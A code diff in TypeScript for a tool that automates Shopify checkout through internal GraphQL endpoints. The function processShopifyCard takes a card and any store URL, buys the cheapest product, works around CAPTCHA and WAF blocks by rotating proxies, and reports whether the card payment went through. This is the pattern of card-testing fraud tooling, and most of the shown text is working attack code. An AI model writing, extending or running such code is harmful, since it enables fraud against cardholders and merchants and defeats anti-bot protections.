-            if (asString(amount.amount)) result.delamount = asString(amount.amount);
-            break;
-          }
-        }
-        if (result.handle) break;
+  if (asString(payment.__typename) === "FilledPaymentTerms") {
+    const available = asArray(payment.availablePaymentLines).map(asRecord);
+    let best: Json | null = null;
+    for (const entry of available) {
+      const pm = asRecord(entry.paymentMethod);
+      const identifier = asString(pm.paymentMethodIdentifier);
+      if (!identifier) continue;
+      const flex = Boolean(
+        pm.paymentFlexibilityPaymentTermsTemplate ||
+          pm.paymentFlexibility ||
+          pm.flexibility ||
+          asString(pm.name).toLowerCase().includes("installment") ||
+          asString(pm.name).toLowerCase().includes("klarna") ||
+          asString(pm.name).toLowerCase().includes("afterpay"),
+      );
+      if (flex) continue;
+      if (pm.checkoutHostedFields) {
+        best = pm;
+        break;
       }
+      if (best === null) best = pm;
     }
-
-    if (available.length > 0 && (!result.delamount || result.delamount === "0.00")) {
-      const first = available[0] as Json;
-      const amount = asRecord(asRecord(first.amount).value);
-      if (asString(amount.amount)) result.delamount = asString(amount.amount);
+    if (best) {
+      out.paymentIdentifier = asString(best.paymentMethodIdentifier);
+      out.gateway = asString(best.extensibilityDisplayName) || asString(best.name) || null;
     }
-
-    const collected = new Map<string, Json>();
-    const addRate = (strategy: Json) => {
-      const handle = asString(strategy.handle);
-      if (!handle) return;
-      const amount = asRecord(asRecord(strategy.amount).value);
-      collected.set(handle, {
-        handle,
-        title: asString(strategy.title),
-        amount: asString(amount.amount),
-      });
-    };
-    for (const strategy of available) addRate(strategy);
-    for (const dest of destinationStrategies) {
-      for (const strategy of asArray(dest.deliveryStrategies).map(asRecord)) addRate(strategy);
-    }
-    result.rates = [...collected.values()];
   }
-
-  if (Object.keys(buyerProposal).length > 0) {
-    const buyerDelivery = asRecord(buyerProposal.delivery);
-    const buyerLines = asArray(buyerDelivery.deliveryLines).map(asRecord);
-    if (buyerLines.length > 0) {
-      const firstBuyer = buyerLines[0] as Json;
-      const buyerMethodTypes = asArray(firstBuyer.deliveryMethodTypes);
-      if (buyerMethodTypes.length > 0) {
-        result.isShipping = asString(buyerMethodTypes[0]);
-        result.requiresShipping = result.isShipping === "SHIPPING";
-      }
-      if (!result.handle) {
-        const selected = asRecord(firstBuyer.selectedDeliveryStrategy);
-        if (asString(selected.handle)) result.handle = asString(selected.handle);
-      }
-    }
-    if (buyerProposal.isShippingRequired === true) result.requiresShipping = true;
+  const paymentLines = asArray(payment.paymentLines);
+  if (paymentLines.length > 0) {
+    const first = asRecord(paymentLines[0]);
+    const stableId = asString(first.stableId);
+    if (stableId) out.paymentStableId = stableId;
+    if (first.dueAt !== null && first.dueAt !== undefined) out.paymentDueAt = first.dueAt;
+    const special = asString(first.specialInstructions);
+    if (special) out.paymentSpecial = special;
   }
-
-  const expectations = asRecord(sellerProposal.deliveryExpectations);
-  const expectationsList = asArray(expectations.deliveryExpectations).map(asRecord);
-  const pollDelay = expectations.pollDelay;
-  const taskId = asString(expectations.taskId);
-  if (typeof pollDelay === "number" && taskId && !result.handle && result.requiresShipping) {
-    result.pollDelay = pollDelay;
-    result.pollTaskId = taskId;
-    result.needsShippingPoll = true;
-  } else if (!result.handle && result.requiresShipping) {
-    result.pollDelay = 1000;
-    result.needsShippingPoll = true;
+  const pft = payment.paymentFlexibilityPaymentTermsTemplate;
+  if (pft && typeof pft === "object" && !Array.isArray(pft) && asString(asRecord(pft).id)) {
+    out.flexibilityTerms = pft;
   }
-
-  for (const expectation of expectationsList) {
-    const signed = asString(expectation.signedHandle);
-    if (signed) result.signedHandles.push(signed);
-  }
-
-  const tax = asRecord(sellerProposal.tax);
-  const taxValue = asRecord(asRecord(tax.totalTaxAmount).value);
-  result.tax = asString(taxValue.amount) || "0.00";
-  result.currencycode = asString(taxValue.currencyCode) || asString(sellerProposal.currencyCode);
-
-  const runningTotal = asRecord(sellerProposal.runningTotal);
-  const runningValue = asRecord(runningTotal.value);
-  result.totalamt = asString(runningValue.amount) || "0.00";
-
-  const merchandise = asRecord(sellerProposal.merchandise);
-  const merchandiseLines = asArray(merchandise.merchandiseLines).map(asRecord);
-  if (merchandiseLines.length > 0) {
-    const firstLine = merchandiseLines[0] as Json;
-    result.stableId = asString(firstLine.stableId);
-    const merch = asRecord(firstLine.merchandise);
-    const price = asRecord(merch.price);
-    result.price = asString(price.amount) || "0.00";
-    const variantFull = asString(merch.variantId);
-    if (variantFull) result.variantId = variantFull.split("/").at(-1) ?? "";
-    if (merch.requiresShipping === true) result.requiresShipping = true;
-  }
-
-  let captcha = asRecord(sellerProposal.captcha);
-  if (Object.keys(captcha).length === 0) captcha = asRecord(negoResult.captcha);
-  if (captcha.__typename === "PendingTerms") {
-    captcha = {};
-  }
-  if (Object.keys(captcha).length > 0) {
-    result.captcha = {
-      provider: asString(captcha.provider),
-      challenge: asString(captcha.challenge),
-      token: asString(captcha.token),
-    };
-    result.captchaSitekey = asString(captcha.sitekey) || asString(captcha.siteKey);
-    result.captchaRqdata = asString(captcha.rqdata) || asString(captcha.rqData);
-  }
-
-  return result;
+  return out;
 }
 
-function streetAddress(address: BuyerAddress, country: string, withCoordinates: boolean): Json {
-  const base: Json = {
-    address1: address.street,
-    address2: address.address2,
-    city: address.city,
+function extractMerchStableId(deliveryLine: Json): string {
+  const tm = asRecord(deliveryLine.targetMerchandise);
+  for (const key of ["linesV2", "lines"]) {
+    const lines = tm[key];
+    if (Array.isArray(lines) && lines.length > 0) {
+      const sid = asString(asRecord(lines[0]).stableId);
+      if (sid) return sid;
+    }
+  }
+  const tml = asRecord(deliveryLine.targetMerchandiseLines);
+  const lines = asRecord(tml).lines;
+  if (Array.isArray(lines) && lines.length > 0) {
+    const sid = asString(asRecord(lines[0]).stableId);
+    if (sid) return sid;
+  }
+  return asString(deliveryLine.stableId);
+}
+
+function resolveDeliveryStrategy(deliveryLine: Json): string {
+  const strategies = asArray(deliveryLine.availableDeliveryStrategies).map(asRecord);
+  const candidates = strategies.filter((strategy) => asString(strategy.handle));
+  if (candidates.length > 0) {
+    const priced: Array<{ strategy: Json; price: number }> = [];
+    for (const strategy of candidates) {
+      const amount = asRecord(asRecord(strategy.amount).value).amount;
+      if (amount !== null && amount !== undefined) {
+        const value = Number(amount);
+        if (Number.isFinite(value)) priced.push({ strategy, price: value });
+      }
+    }
+    priced.sort((left, right) => left.price - right.price);
+    if (priced.length > 0) return asString(priced[0]?.strategy.handle);
+    return asString(candidates[0]?.handle);
+  }
+  const selected = asRecord(deliveryLine.selectedDeliveryStrategy);
+  return asString(selected.handle);
+}
+
+function extractRequiresShippingFromLine(deliveryLine: Json): boolean | undefined {
+  const tm = asRecord(deliveryLine.targetMerchandise);
+  const lines = Array.isArray(tm.linesV2)
+    ? tm.linesV2
+    : Array.isArray(tm.lines)
+      ? tm.lines
+      : [];
+  if (lines.length > 0) {
+    const merch = asRecord(asRecord(lines[0]).merchandise);
+    if ("requiresShipping" in merch) return Boolean(merch.requiresShipping);
+  }
+  return undefined;
+}
+
+function hasActiveCaptcha(sellerProposal: Json): boolean {
+  const cap = asRecord(sellerProposal.captcha);
+  const typeName = asString(cap.__typename);
+  if (typeName === "Captcha") {
+    const provider = cap.provider;
+    return provider !== null && provider !== undefined && provider !== "PENDING";
+  }
+  return false;
+}
+
+function billingStreet(buyer: { street: string; address2: string; city: string; state: string; postcode: string; firstName: string; lastName: string; phone: string }, country: string): Json {
+  return {
+    address1: buyer.street,
+    address2: buyer.address2 || "",
+    city: buyer.city,
     countryCode: country,
-    postalCode: address.postcode,
-    firstName: address.firstName,
-    lastName: address.lastName,
-    zoneCode: address.state,
-    phone: address.phone,
+    postalCode: buyer.postcode,
+    firstName: buyer.firstName,
+    lastName: buyer.lastName,
+    zoneCode: buyer.state,
+    phone: buyer.phone || "",
   };
-  if (withCoordinates && address.latitude !== undefined && address.longitude !== undefined) {
-    base.coordinates = { latitude: address.latitude, longitude: address.longitude };
-  }
-  return base;
 }
 
-function proposalPayload(
-  cart: CartResult,
-  variantId: string,
-  price: string,
-  captchaToken: string | null,
-  captchaChallenge: string,
-  pollTaskId: string | null,
-): Json {
-  const address = cart.address;
-  const country = address.country;
-  const currency = address.currency;
-  const deliveryLine: Json = {
-    destination: {
-      partialStreetAddress: {
-        ...streetAddress(address, country, true),
-        oneTimeUse: false,
-      },
-    },
+function paymentMethodWrapper(direct: Json): Json {
+  return {
+    directPaymentMethod: direct,
+    giftCardPaymentMethod: null,
+    ownedGiftCardPaymentMethod: null,
+    redeemablePaymentMethod: null,
+    walletPaymentMethod: null,
+    walletsPlatformPaymentMethod: null,
+    localPaymentMethod: null,
+    paymentOnDeliveryMethod: null,
+    paymentOnDeliveryMethod2: null,
+    manualPaymentMethod: null,
+    customPaymentMethod: null,
+    offsitePaymentMethod: null,
+    customOnsitePaymentMethod: null,
+    deferredPaymentMethod: null,
+    customerCreditCardPaymentMethod: null,
+    paypalBillingAgreementPaymentMethod: null,
+    remotePaymentInstrument: null,
+  };
+}
+
+function targetMerchandiseLines(stableId: string): Json {
+  return stableId ? { lines: [{ stableId }] } : { any: true };
+}
+
+function noneDeliveryLine(stableId: string): Json {
+  return {
     selectedDeliveryStrategy: {
       deliveryStrategyMatchingConditions: {
         estimatedTimeInTransit: { any: true },
@@ -609,706 +712,1237 @@ function proposalPayload(
       },
       options: {},
     },
-    targetMerchandiseLines: { any: true },
-    deliveryMethodTypes: ["SHIPPING", "LOCAL"],
+    targetMerchandiseLines: targetMerchandiseLines(stableId),
+    deliveryMethodTypes: ["NONE"],
     expectedTotalPrice: { any: true },
     destinationChanged: true,
   };
+}
 
-  const variables: Json = {
-    sessionInput: { sessionToken: cart.sessionToken },
-    queueToken: cart.queueToken,
-    discounts: { lines: [], acceptUnexpectedDiscounts: true },
-    delivery: {
-      deliveryLines: [deliveryLine],
-      noDeliveryRequired: [],
-      useProgressiveRates: false,
-      prefetchShippingRatesStrategy: null,
-      supportsSplitShipping: true,
+function initialShippingLine(street: Json, stableId: string): Json {
+  return {
+    destination: { partialStreetAddress: { ...street } },
+    selectedDeliveryStrategy: {
+      deliveryStrategyMatchingConditions: {
+        estimatedTimeInTransit: { any: true },
+        shipments: { any: true },
+      },
+      options: {},
     },
-    deliveryExpectations: {
-      deliveryExpectationLines: pollTaskId ? [{ taskId: pollTaskId }] : [],
-    },
-    merchandise: {
-      merchandiseLines: [
-        {
-          stableId: cart.stableId,
-          merchandise: {
-            productVariantReference: {
-              id: `gid://shopify/ProductVariantMerchandise/${variantId}`,
-              variantId: `gid://shopify/ProductVariant/${variantId}`,
-              properties: [{ name: "_minimum_allowed", value: { string: "" } }],
-              sellingPlanId: null,
-              sellingPlanDigest: null,
-            },
-          },
-          quantity: { items: { value: 1 } },
-          expectedTotalPrice: { value: { amount: price, currencyCode: currency } },
-          lineComponentsSource: null,
-          lineComponents: [],
-        },
-      ],
-    },
-    payment: {
-      totalAmount: { any: true },
-      paymentLines: [],
-      billingAddress: { streetAddress: streetAddress(address, country, false) },
-    },
-    buyerIdentity: {
-      customer: { presentmentCurrency: currency, countryCode: country },
-      email: address.email,
-      emailChanged: address.emailChanged,
-      phoneCountryCode: country,
-      marketingConsent: [],
-      shopPayOptInPhone: { countryCode: country },
-      rememberMe: false,
-    },
-    tip: { tipLines: [] },
-    taxes: {
-      proposedAllocations: null,
-      proposedTotalAmount: null,
-      proposedTotalIncludedAmount: { value: { amount: "0", currencyCode: currency } },
-      proposedMixedStateTotalAmount: null,
-      proposedExemptions: [],
-    },
-    note: { message: null, customAttributes: [] },
-    localizationExtension: { fields: [] },
-    nonNegotiableTerms: null,
-    scriptFingerprint: {
-      signature: null,
-      signatureUuid: null,
-      lineItemScriptChanges: [],
-      paymentScriptChanges: [],
-      shippingScriptChanges: [],
-    },
-    optionalDuties: { buyerRefusesDuties: false },
+    targetMerchandiseLines: targetMerchandiseLines(stableId),
+    deliveryMethodTypes: ["SHIPPING"],
+    expectedTotalPrice: { any: true },
+    destinationChanged: true,
   };
-
-  if (captchaToken) {
-    variables.captcha = {
-      provider: "hcaptcha",
-      challenge: captchaChallenge || "comparison_challenge_type",
-      token: captchaToken,
-    };
-  }
-
-  return { query: PROPOSAL_QUERY, variables, operationName: "Proposal" };
 }
 
-export async function sendProposal(
-  session: Session,
-  cart: CartResult,
-  variantId: string,
-  price: string,
-  captchaToken: string | null,
-  captchaChallenge: string,
-): Promise<ProposalData | null> {
-  const token = cleanCheckoutToken(cart.checkoutUrl, session.base, cart.stableId);
-  const url = `${session.base}/checkouts/unstable/graphql?operationName=Proposal`;
-  const headers = checkoutHeaders(session, token, cart.sessionToken, "proposal");
-
-  for (let attempt = 0; attempt < 3; attempt += 1) {
-    try {
-      const response = await session.request(url, {
-        method: "POST",
-        headers,
-        body: JSON.stringify(proposalPayload(cart, variantId, price, captchaToken, captchaChallenge, null)),
-      });
-      if (response.status !== 200) {
-        await response.text();
-        continue;
-      }
-      const payload: unknown = await response.json();
-      let extracted = extractProposal(payload);
-      if (!extracted.currencycode) extracted.currencycode = cart.address.currency;
-
-      if (extracted.needsShippingPoll && extracted.requiresShipping) {
-        const delayMs = extracted.pollDelay ?? 500;
-        const waitMs = Math.max(150, Math.min(delayMs, 500));
-        for (let pollAttempt = 0; pollAttempt < 3; pollAttempt += 1) {
-          await Bun.sleep(waitMs);
-          const pollResponse = await session.request(url, {
-            method: "POST",
-            headers,
-            body: JSON.stringify(
-              proposalPayload(
-                cart,
-                variantId,
-                price,
-                captchaToken,
-                captchaChallenge,
-                extracted.pollTaskId,
-              ),
-            ),
-          });
-          if (pollResponse.status !== 200) {
-            await pollResponse.text();
-            continue;
-          }
-          const pollJson: unknown = await pollResponse.json();
-          const pollData = extractProposal(pollJson);
-          if (!pollData.currencycode) pollData.currencycode = cart.address.currency;
-          if (pollData.handle || !pollData.needsShippingPoll) {
-            extracted = pollData;
-            break;
-          }
-        }
-      }
-
-      if (extracted.queueToken === "") extracted.queueToken = cart.queueToken;
-      return extracted;
-    } catch {
-      continue;
-    }
-  }
-
-  return null;
-}
-
-function randomSuffix(length: number): string {
-  const alphabet = "abcdefghijklmnopqrstuvwxyz0123456789";
-  let out = "";
-  for (let index = 0; index < length; index += 1) {
-    out += alphabet[Math.floor(Math.random() * alphabet.length)];
-  }
-  return out;
-}
-
-function submitPayload(
-  session: Session,
-  cart: CartResult,
-  proposal: ProposalData,
-  variantId: string,
-  cctoken: string,
-  token: string,
-): Json {
-  const address = cart.address;
-  const country = address.country;
-  const currencyCode = proposal.currencycode || cart.address.currency;
-  const requiresShipping = proposal.requiresShipping;
-  const deliveryHandle = proposal.handle;
-  const deliveryAmount = proposal.delamount || "0.00";
-  const totalAmount = proposal.totalamt || proposal.price || "0.00";
-  const taxAmount = proposal.tax || "0.00";
-
-  const signedHandles = proposal.signedHandles;
-  const deliveryExpectationLines = signedHandles.length > 0
-    ? signedHandles.map((handle) => ({ signedHandle: handle }))
-    : proposal.pollTaskId
-      ? [{ taskId: proposal.pollTaskId }]
-      : [];
-
-  let deliveryLine: Json;
-  if (requiresShipping && deliveryHandle) {
-    const street: Json = { ...streetAddress(address, country, false), oneTimeUse: false };
-    const coords = proposal.destinationCoords ?? (
-      address.latitude !== undefined && address.longitude !== undefined
-        ? { latitude: address.latitude, longitude: address.longitude }
-        : null
-    );
-    if (coords) street.coordinates = coords;
-    deliveryLine = {
-      destination: { streetAddress: street },
-      selectedDeliveryStrategy: {
-        deliveryStrategyByHandle: { handle: deliveryHandle, customDeliveryRate: false },
-        options: {},
-      },
-      targetMerchandiseLines: { lines: [{ stableId: cart.stableId }] },
-      deliveryMethodTypes: ["SHIPPING"],
-      expectedTotalPrice: { value: { amount: deliveryAmount, currencyCode } },
-      destinationChanged: false,
-    };
-  } else if (requiresShipping) {
-    deliveryLine = {
-      destination: { streetAddress: { ...streetAddress(address, country, false), oneTimeUse: false } },
-      selectedDeliveryStrategy: {
-        deliveryStrategyMatchingConditions: {
-          estimatedTimeInTransit: { any: true },
-          shipments: { any: true },
-        },
-        options: {},
-      },
-      targetMerchandiseLines: { lines: [{ stableId: cart.stableId }] },
-      deliveryMethodTypes: ["SHIPPING"],
-      expectedTotalPrice: { any: true },
-      destinationChanged: true,
+function shippingDeliveryLine(stableId: string, strategyHandle: string, street: Json): Json {
+  const line: Json = {
+    destination: { streetAddress: { ...street } },
+    targetMerchandiseLines: targetMerchandiseLines(stableId),
+    deliveryMethodTypes: ["SHIPPING"],
+    expectedTotalPrice: { any: true },
+    destinationChanged: true,
+  };
+  if (strategyHandle) {
+    line.selectedDeliveryStrategy = {
+      deliveryStrategyByHandle: { handle: strategyHandle, customDeliveryRate: false },
+      options: {},
     };
   } else {
-    deliveryLine = {
-      selectedDeliveryStrategy: {
-        deliveryStrategyMatchingConditions: {
-          estimatedTimeInTransit: { any: true },
-          shipments: { any: true },
-        },
-        options: {},
+    line.selectedDeliveryStrategy = {
+      deliveryStrategyMatchingConditions: {
+        estimatedTimeInTransit: { any: true },
+        shipments: { any: true },
       },
-      targetMerchandiseLines: { lines: [{ stableId: cart.stableId }] },
-      deliveryMethodTypes: ["NONE"],
-      expectedTotalPrice: { any: true },
-      destinationChanged: true,
+      options: {},
     };
   }
-
-  const billingStreet = streetAddress(address, country, false);
-
-  return {
-    query: SUBMIT_QUERY,
-    variables: {
-      input: {
-        sessionInput: { sessionToken: cart.sessionToken },
-        queueToken: cart.queueToken,
-        discounts: { lines: [], acceptUnexpectedDiscounts: true },
-        delivery: {
-          deliveryLines: [deliveryLine],
-          noDeliveryRequired: [],
-          useProgressiveRates: false,
-          prefetchShippingRatesStrategy: null,
-          supportsSplitShipping: true,
-        },
-        deliveryExpectations: { deliveryExpectationLines },
-        merchandise: {
-          merchandiseLines: [
-            {
-              stableId: cart.stableId,
-              merchandise: {
-                productVariantReference: {
-                  id: `gid://shopify/ProductVariantMerchandise/${variantId}`,
-                  variantId: `gid://shopify/ProductVariant/${variantId}`,
-                  properties: [],
-                  sellingPlanId: null,
-                  sellingPlanDigest: null,
-                },
-              },
-              quantity: { items: { value: 1 } },
-              expectedTotalPrice: { value: { amount: proposal.price || "0.00", currencyCode } },
-              lineComponentsSource: null,
-              lineComponents: [],
-            },
-          ],
-        },
-        payment: {
-          totalAmount: { any: true },
-          paymentLines: [
-            {
-              paymentMethod: {
-                directPaymentMethod: {
-                  paymentMethodIdentifier: cart.paymentMethodIdentifier,
-                  sessionId: cctoken,
-                  billingAddress: { streetAddress: billingStreet },
-                  cardSource: null,
-                },
-                giftCardPaymentMethod: null,
-                redeemablePaymentMethod: null,
-                walletPaymentMethod: null,
-                walletsPlatformPaymentMethod: null,
-                localPaymentMethod: null,
-                paymentOnDeliveryMethod: null,
-                paymentOnDeliveryMethod2: null,
-                manualPaymentMethod: null,
-                customPaymentMethod: null,
-                offsitePaymentMethod: null,
-                customOnsitePaymentMethod: null,
-                deferredPaymentMethod: null,
-                customerCreditCardPaymentMethod: null,
-                paypalBillingAgreementPaymentMethod: null,
-              },
-              amount: { value: { amount: totalAmount, currencyCode } },
-              dueAt: null,
-            },
-          ],
-          billingAddress: { streetAddress: billingStreet },
-        },
-        buyerIdentity: {
-          customer: { presentmentCurrency: currencyCode, countryCode: country },
-          email: address.email,
-          emailChanged: address.emailChanged,
-          phoneCountryCode: country,
-          marketingConsent: [],
-          shopPayOptInPhone: { countryCode: country },
-        },
-        tip: { tipLines: [] },
-        taxes: {
-          proposedAllocations: null,
-          proposedTotalAmount: { value: { amount: taxAmount, currencyCode } },
-          proposedTotalIncludedAmount: null,
-          proposedMixedStateTotalAmount: null,
-          proposedExemptions: [],
-        },
-        note: { message: null, customAttributes: [] },
-        localizationExtension: { fields: [] },
-        nonNegotiableTerms: null,
-        scriptFingerprint: {
-          signature: null,
-          signatureUuid: null,
-          lineItemScriptChanges: [],
-          paymentScriptChanges: [],
-          shippingScriptChanges: [],
-        },
-        optionalDuties: { buyerRefusesDuties: false },
-      },
-      attemptToken: `${token}-${randomSuffix(12)}`,
-      metafields: [],
-      analytics: {
-        requestUrl: `${session.base}/checkouts/cn/${token}`,
-        pageId: cart.stableId,
-      },
-    },
-    operationName: "SubmitForCompletion",
-  };
+  return line;
 }
 
-export type SubmitOutcome = {
-  readonly receiptId: string;
-  readonly receiptType: string;
-  readonly errorCode: string;
-  readonly errorCodes: string[];
-};
+export async function processShopifyCard(
+  card: ShopifyCardInput,
+  siteUrl: string,
+  variantId: string | null,
+  proxyUrl: string | undefined,
+): Promise<ShopifyFlowOutcome> {
+  let gatewayFinal = "UNKNOWN";
+  let currency = "USD";
+  let priceFallback = "0.00";
 
-function submitResult(payload: unknown): SubmitOutcome {
-  const root = asRecord(payload);
-  const data = asRecord(root.data);
-  const submit = asRecord(data.submitForCompletion);
-  const receipt = asRecord(submit.receipt);
-  const errors = asArray(submit.errors).map(asRecord);
-  return {
-    receiptId: asString(receipt.id),
-    receiptType: asString(receipt.__typename),
-    errorCode: asString(errors[0]?.code),
-    errorCodes: errors.map((error) => asString(error.code)),
-  };
-}
+  const { origin, variantHint, productHandle } = normalizeSiteUrl(siteUrl);
+  if (!origin) {
+    return { success: false, message: "Invalid site URL", gateway: gatewayFinal, price: priceFallback, currency };
+  }
+  if (!variantId && variantHint) variantId = variantHint;
 
-export async function sendSubmit(
-  session: Session,
-  cart: CartResult,
-  proposal: ProposalData,
-  variantId: string,
-  cctoken: string,
-  captchaToken: string | null,
-): Promise<SubmitOutcome | null> {
-  const token = cleanCheckoutToken(cart.checkoutUrl, session.base, cart.stableId);
-  const url = `${session.base}/checkouts/unstable/graphql?operationName=SubmitForCompletion`;
-  const headers = checkoutHeaders(session, token, cart.sessionToken, "submit");
+  let ourl = origin;
+  const session = createShopifySession(ourl, proxyUrl);
 
-  for (let attempt = 0; attempt < 3; attempt += 1) {
-    try {
-      let payload = submitPayload(session, cart, proposal, variantId, cctoken, token);
-      if (captchaToken) {
-        const variables = asRecord(payload.variables);
-        const input = asRecord(variables.input);
-        input.captcha = {
-          provider: "hcaptcha",
-          challenge: asString(asRecord(proposal.captcha).challenge) || "comparison_challenge_type",
-          token: captchaToken,
-        };
-        variables.input = input;
-        payload = { ...payload, variables };
+  try {
+    // Warmup root
+    let warmOk = false;
+    for (let attempt = 0; attempt < 2; attempt += 1) {
+      try {
+        await session.request(`${ourl}/`, { method: "GET", headers: buildDocumentHeaders() });
+        warmOk = true;
+        break;
+      } catch (error) {
+        if (attempt < 1) await Bun.sleep(500);
+        else void error;
       }
+    }
+    if (!warmOk) {
+      return { success: false, message: "Change Proxy", gateway: gatewayFinal, price: priceFallback, currency };
+    }
 
-      for (let negotiation = 0; negotiation <= 4; negotiation += 1) {
-        if (negotiation > 0) {
-          const variables = asRecord(payload.variables);
-          variables.attemptToken = `${token}-${randomSuffix(12)}`;
-          payload = { ...payload, variables };
+    try {
+      const primary = await fetchPrimaryDomain(session, ourl, buildXhrHeaders(ourl));
+      if (primary && primary !== ourl.replace(/\/+$/, "")) ourl = primary;
+    } catch {
+      // ignore
+    }
+
+    const storeInfo = await fetchStoreCountry(session, ourl);
+    const storeCountry = storeInfo.country;
+    currency = await detectStoreCurrency(session, ourl);
+
+    const variant = variantId ?? null;
+    let candidate: Candidate | null = null;
+    if (!variant) {
+      try {
+        candidate = await fetchCheapestViaSortkey(session, ourl);
+      } catch {
+        candidate = null;
+      }
+      if (!candidate) {
+        try {
+          candidate = await fetchCheapestCandidate(session, ourl);
+        } catch {
+          candidate = null;
         }
+      }
+    }
+    if (!candidate && !variant) {
+      return { success: false, message: "<b>No Purchasable Products!</b>", gateway: gatewayFinal, price: "0.00", currency };
+    }
 
-        const response = await session.request(url, {
-          method: "POST",
-          headers,
-          body: JSON.stringify(payload),
-        });
-        if (response.status !== 200) {
-          await response.text();
+    let numericVariant = variant ?? candidate?.variantId ?? "";
+    if (!numericVariant) {
+      return { success: false, message: "<b>No Purchasable Products!</b>", gateway: gatewayFinal, price: "0.00", currency };
+    }
+    if (!variant && candidate) priceFallback = candidate.price;
+    const handle = candidate?.handle ?? productHandle ?? "";
+
+    let addReferer = handle ? `${ourl}/products/${handle}` : `${ourl}/`;
+    let cartAdd = await storefrontCartAdd(session, ourl, numericVariant, addReferer);
+    if (!cartAdd.ok && cartAdd.message.startsWith("Cart:")) {
+      const bad = new Set<string>([numericVariant]);
+      for (let attempt = 0; attempt < 3; attempt += 1) {
+        const alt =
+          (await fetchCheapestViaSortkey(session, ourl, bad)) ??
+          (await fetchCheapestCandidate(session, ourl, bad));
+        if (!alt) break;
+        numericVariant = alt.variantId;
+        priceFallback = alt.price;
+        const altHandle = alt.handle || handle;
+        addReferer = altHandle ? `${ourl}/products/${altHandle}` : `${ourl}/`;
+        cartAdd = await storefrontCartAdd(session, ourl, numericVariant, addReferer);
+        if (cartAdd.ok) break;
+        bad.add(numericVariant);
+      }
+    }
+    if (!cartAdd.ok) {
+      return { success: false, message: cartAdd.message, gateway: gatewayFinal, price: priceFallback, currency };
+    }
+    const variantIdFinal = cartAdd.variantId;
+    priceFallback = cartAdd.price;
+    const cartRequiresShipping = cartAdd.requiresShipping;
+
+    const cartHtml = await viewCartPage(session, ourl, addReferer);
+    const ckCountry = storeCountry || "US";
+    let checkout = await resolveCheckoutAfterCart(session, ourl, cartHtml, ckCountry);
+    let crtry = 0;
+    while ((!checkout.checkoutUrl || !checkout.text || isWafBlock(checkout.text)) && crtry < 2) {
+      crtry += 1;
+      await Bun.sleep(1000 + crtry * 1000);
+      checkout = await resolveCheckoutAfterCart(session, ourl, cartHtml, ckCountry);
+    }
+    if (checkout.checkoutUrl === "AUTH_REQUIRED") {
+      return { success: false, message: "Site requires login!", gateway: gatewayFinal, price: priceFallback, currency };
+    }
+    if (!checkout.checkoutUrl || !checkout.response) {
+      if (isWafBlock(checkout.text)) {
+        return { success: false, message: "Change Proxy", gateway: gatewayFinal, price: priceFallback, currency };
+      }
+      return { success: false, message: "Failed to get checkout URL", gateway: gatewayFinal, price: priceFallback, currency };
+    }
+
+    const checkoutUrl = checkout.checkoutUrl;
+    const checkoutText = checkout.text;
+    const checkoutOrigin = new URL(checkoutUrl).host;
+    await Bun.sleep(500);
+
+    const sourceId =
+      extractCheckoutSourceId(checkoutUrl) ||
+      crypto.randomUUID().replace(/-/g, "").toUpperCase();
+    const attemptToken = genAttemptToken(sourceId);
+    const pageId = genPageId();
+    const gqlReferer = paymentReferer(checkoutUrl);
+
+    let sst = extractSessionToken(checkoutText, checkout.response.headers);
+    if (!sst) {
+      for (const [start, end] of [
+        ["name=serialized-sessionToken content='\"", "\"'"],
+        ['name="serialized-sessionToken" content=\'"', '"\'' ],
+        ['name="serialized-sessionToken" content="&quot;', "&quot;"],
+        ['name="serialized-sessionToken" content="', '"'],
+        ['"serializedSessionToken":"', '"'],
+        ['data-session-token="', '"'],
+        ['"sessionToken":"', '"'],
+      ] as const) {
+        const found = extractBetween(checkoutText, start, end);
+        if (found) {
+          sst = found.replace(/&quot;/g, "").trim().replace(/^["']|["']$/g, "");
           break;
         }
-
-        const body: unknown = await response.json();
-        const outcome = submitResult(body);
-        if (outcome.receiptId) {
-          return outcome;
-        }
-        if (outcome.errorCodes.length === 0) {
-          return outcome;
-        }
-        if (outcome.errorCodes.some((code) => isCaptchaCode(code))) {
-          return outcome;
-        }
-        if (outcome.errorCodes.some((code) => isTerminalCode(code))) {
-          return outcome;
-        }
-        if (!outcome.errorCodes.some((code) => isNegotiationCode(code)) || negotiation === 4) {
-          return outcome;
-        }
-
-        const sellerProposal = asRecord(asRecord(asRecord(asRecord(body).data).submitForCompletion).sellerProposal);
-        payload = negotiateSubmit(payload, sellerProposal, outcome.errorCodes, proposal, body);
-        const variables = asRecord(payload.variables);
-        const input = asRecord(variables.input);
-        if (input.captcha) {
-          delete input.captcha;
-          variables.input = input;
-          payload = { ...payload, variables };
-        }
-        await Bun.sleep(outcome.errorCodes.includes("WAITING_PENDING_TERMS") ? 500 : 100);
-      }
-    } catch {
-      continue;
-    }
-  }
-
-  return null;
-}
-
-function negotiateSubmit(
-  payload: Json,
-  sellerProposal: Json,
-  errorCodes: readonly string[],
-  proposal: ProposalData,
-  body: unknown,
-): Json {
-  const variables = asRecord(payload.variables);
-  const input = asRecord(variables.input);
-  const taxes = asRecord(input.taxes);
-  const payment = asRecord(input.payment);
-  const paymentLines = asArray(payment.paymentLines).map(asRecord);
-
-  const hasPending = errorCodes.includes("WAITING_PENDING_TERMS");
-  const hasCurrencyMismatch =
-    errorCodes.includes("BUYER_IDENTITY_CURRENCY_NOT_SUPPORTED_BY_SHOP") ||
-    errorCodes.includes("BUYER_IDENTITY_PRESENTMENT_CURRENCY_DOES_NOT_MATCH");
-  const hasDeliveryChanged = errorCodes.includes("DELIVERY_DELIVERY_LINE_DETAIL_CHANGED");
-
-  const taxBlock = asRecord(sellerProposal.tax);
-  const taxValue = asRecord(asRecord(taxBlock.totalTaxAmount).value);
-  const newTax = asString(taxValue.amount) || "0";
-  const runningValue = asRecord(asRecord(sellerProposal.runningTotal).value);
-  const newTotal = asString(runningValue.amount);
-  const sellerCurrency = asString(runningValue.currencyCode) || asString(taxValue.currencyCode);
-  const newQueueToken =
-    asString(asRecord(asRecord(asRecord(body).data).submitForCompletion).queueToken) ||
-    asString(sellerProposal.queueToken);
-
-  const taxCurrency = asString(asRecord(asRecord(taxes.proposedTotalAmount).value).currencyCode);
-  taxes.proposedTotalAmount = { value: { amount: newTax, currencyCode: taxCurrency || proposal.currencycode } };
-  input.taxes = taxes;
-
-  if (newTotal && !hasPending && paymentLines.length > 0) {
-    const line = paymentLines[0] as Json;
-    const lineCurrency = asString(asRecord(asRecord(line.amount).value).currencyCode);
-    line.amount = { value: { amount: newTotal, currencyCode: lineCurrency || proposal.currencycode } };
